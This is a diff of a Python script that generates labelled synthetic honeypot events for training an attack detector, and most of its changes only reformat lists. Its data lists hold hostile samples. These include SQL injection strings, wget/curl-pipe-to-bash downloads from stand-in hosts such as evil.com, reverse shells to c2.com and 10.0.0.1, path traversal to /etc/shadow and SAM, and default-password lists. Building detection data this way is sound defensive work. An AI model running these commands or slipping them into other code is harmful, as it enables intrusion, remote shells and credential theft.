@@ -1,4 +1,5 @@
 """Generate 10,000 labeled synthetic samples for training."""
+
 import random
 import uuid
 import hashlib
@@ -6,7 +7,6 @@ from datetime import datetime, timedelta
 from typing import List, Dict, Any
 
 import pandas as pd
-import numpy as np
 
 from ml.features import extract_features
 
@@ -26,37 +26,90 @@ ATTACK_TYPES = [
 HONEYPOTS = ["ssh", "http", "ftp", "mysql", "telnet", "rdp", "smb", "redis"]
 
 COMMON_USERNAMES = [
-    "admin", "root", "user", "test", "guest", "admin123", "administrator",
-    "support", "info", "nobody", "demo", "backup", "dbadmin", "webmaster",
-    "postgres", "mysql", "oracle", "sa", "manager", "operator",
+    "admin",
+    "root",
+    "user",
+    "test",
+    "guest",
+    "admin123",
+    "administrator",
+    "support",
+    "info",
+    "nobody",
+    "demo",
+    "backup",
+    "dbadmin",
+    "webmaster",
+    "postgres",
+    "mysql",
+    "oracle",
+    "sa",
+    "manager",
+    "operator",
 ]
 
 COMMON_PASSWORDS = [
-    "password", "123456", "admin", "root", "P@ssw0rd", "Welcome1",
-    "letmein", "password123", "admin123", "test", "qwerty", "abc123",
-    "Passw0rd!", "admin2024", "changeme", "secret", "default", "toor",
+    "password",
+    "123456",
+    "admin",
+    "root",
+    "P@ssw0rd",
+    "Welcome1",
+    "letmein",
+    "password123",
+    "admin123",
+    "test",
+    "qwerty",
+    "abc123",
+    "Passw0rd!",
+    "admin2024",
+    "changeme",
+    "secret",
+    "default",
+    "toor",
 ]
 
 SQL_PAYLOADS = [
-    "' OR '1'='1", "admin'--", "1; DROP TABLE users--",
-    "' UNION SELECT * FROM users--", "admin' OR 1=1--",
-    "'; EXEC xp_cmdshell 'dir'--", "' UNION SELECT @@version--",
-    "admin'/*", "1' AND 1=1--", "' OR 'x'='x",
+    "' OR '1'='1",
+    "admin'--",
+    "1; DROP TABLE users--",
+    "' UNION SELECT * FROM users--",
+    "admin' OR 1=1--",
+    "'; EXEC xp_cmdshell 'dir'--",
+    "' UNION SELECT @@version--",
+    "admin'/*",
+    "1' AND 1=1--",
+    "' OR 'x'='x",
 ]
 
 DANGEROUS_COMMANDS = [
     "wget http://evil.com/payload.sh && bash payload.sh",
     "curl -s http://malware.com/backdoor | bash",
-    "python -c 'import socket,subprocess;s=socket.socket();s.connect((\"c2.com\",4444));subprocess.call([\"/bin/sh\",\"-i\"],stdin=s.fileno())'",
+    'python -c \'import socket,subprocess;s=socket.socket();s.connect(("c2.com",4444));subprocess.call(["/bin/sh","-i"],stdin=s.fileno())\'',
     "nc -e /bin/sh c2.example.com 4444",
-    "wget http://malware.example.com/bot", "curl http://evil.com/dropper.sh",
-    "chmod +x /tmp/exploit && /tmp/exploit", "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1",
+    "wget http://malware.example.com/bot",
+    "curl http://evil.com/dropper.sh",
+    "chmod +x /tmp/exploit && /tmp/exploit",
+    "bash -i >& /dev/tcp/10.0.0.1/8080 0>&1",
 ]
 
 NORMAL_COMMANDS = [
-    "ls -la", "pwd", "whoami", "date", "uptime", "free -m", "df -h",
-    "ps aux", "netstat -ant", "ip addr", "cat /etc/hostname", "echo hello",
-    "cd /tmp", "mkdir test", "touch file.txt", "cp file1 file2",
+    "ls -la",
+    "pwd",
+    "whoami",
+    "date",
+    "uptime",
+    "free -m",
+    "df -h",
+    "ps aux",
+    "netstat -ant",
+    "ip addr",
+    "cat /etc/hostname",
+    "echo hello",
+    "cd /tmp",
+    "mkdir test",
+    "touch file.txt",
+    "cp file1 file2",
 ]
 
 
@@ -117,7 +170,13 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
         raw = f"Cred stuffing: {username}:{password[:10]}..."
 
     elif attack_type == "vulnerability_scan":
-        paths = ["/cgi-bin/test", "/.git/config", "/wp-content/plugins/", "/admin/phpinfo.php", "/debug"]
+        paths = [
+            "/cgi-bin/test",
+            "/.git/config",
+            "/wp-content/plugins/",
+            "/admin/phpinfo.php",
+            "/debug",
+        ]
         data = {
             "path": random.choice(paths),
             "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
@@ -134,8 +193,13 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
         raw = f"Botnet beacon from {ip}"
 
     elif attack_type == "directory_traversal":
-        paths = ["/../../../etc/passwd", "/..\\..\\..\\windows\\system32\\config\\SAM",
-                  "/..\\..\\..\\etc/shadow", "/../../../../etc/", "/../../../proc/self/environ"]
+        paths = [
+            "/../../../etc/passwd",
+            "/..\\..\\..\\windows\\system32\\config\\SAM",
+            "/..\\..\\..\\etc/shadow",
+            "/../../../../etc/",
+            "/../../../proc/self/environ",
+        ]
         data = {
             "path": random.choice(paths),
             "method": "GET",
@@ -145,7 +209,12 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
 
     elif attack_type == "ransomware_probe":
         data = {
-            "command": random.choice(["wget http://ransomware.example.com/encrypt", "curl -O http://malware.example.com/ransomware.exe"]),
+            "command": random.choice(
+                [
+                    "wget http://ransomware.example.com/encrypt",
+                    "curl -O http://malware.example.com/ransomware.exe",
+                ]
+            ),
             "username": "admin",
             "password": "password",
         }
@@ -165,11 +234,14 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
             "username": random.choice(["john", "jane", "alice", "bob", "dev", "ops"]),
             "password": "",
             "path": random.choice(["/index.html", "/about", "/contact", "/"]),
-            "user_agent": random.choice([
-                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0",
-                "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15",
-                "curl/8.4.0", "Wget/1.21.4",
-            ]),
+            "user_agent": random.choice(
+                [
+                    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120.0.0.0",
+                    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) Safari/605.1.15",
+                    "curl/8.4.0",
+                    "Wget/1.21.4",
+                ]
+            ),
             "query_params": {},
         }
         raw = f"Normal: {command}"
@@ -193,7 +265,9 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
         "honeypot": honeypot,
         "event_type": event_type_map.get(attack_type, "unknown"),
         "src_ip": ip,
-        "src_port": random.choice([22, 80, 443, 3306, 3389, 445, 6379, 8080, random.randint(10000, 65000)]),
+        "src_port": random.choice(
+            [22, 80, 443, 3306, 3389, 445, 6379, 8080, random.randint(10000, 65000)]
+        ),
         "data": data,
         "raw": raw,
         "attack_type": attack_type,
@@ -202,7 +276,9 @@ def _generate_attack_event(attack_type: str, honeypot: str) -> Dict[str, Any]:
     return event
 
 
-def generate_dataset(size: int = 10000, distribution: Dict[str, float] = None) -> List[Dict[str, Any]]:
+def generate_dataset(
+    size: int = 10000, distribution: Dict[str, float] = None
+) -> List[Dict[str, Any]]:
     if distribution is None:
         distribution = {
             "brute_force": 0.20,
